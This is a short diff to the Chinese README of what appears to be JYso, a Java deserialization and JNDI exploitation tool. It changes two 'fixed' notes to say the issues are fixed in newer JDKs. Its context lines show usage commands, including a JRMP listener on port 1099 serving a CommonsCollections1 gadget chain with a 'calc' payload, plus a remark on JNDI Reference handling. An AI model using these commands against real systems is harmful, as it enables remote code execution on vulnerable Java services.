@@ -67,7 +67,7 @@ java -jar JYso-[version].jar -j -i 127.0.0.1
 java -cp JYso-[version].jar com.qi4l.Jyso.exploit.JRMPListener 1099 -g CommonsCollections1 -p calc
 ```
 
-修复了
+新版jdk中已修复
 
 ![image](https://github.com/user-attachments/assets/97d335ec-2812-4713-92a4-14ee5e5d5d83)
 
@@ -80,7 +80,7 @@ java -cp JYso-[version].jar com.qi4l.Jyso.exploit.JRMPListener 1099 -g CommonsCo
 
 利用本地Factory进行攻击时，可以通过设置objectClass为javaNamingReference来避免进行反序列化，利用decodeReference来还原Factory对象
 
-修复了
+新版jdk中已修复
 
 ![image](https://github.com/user-attachments/assets/51eecba3-3e3c-4dd7-b0ab-4b2cca911a94)
 
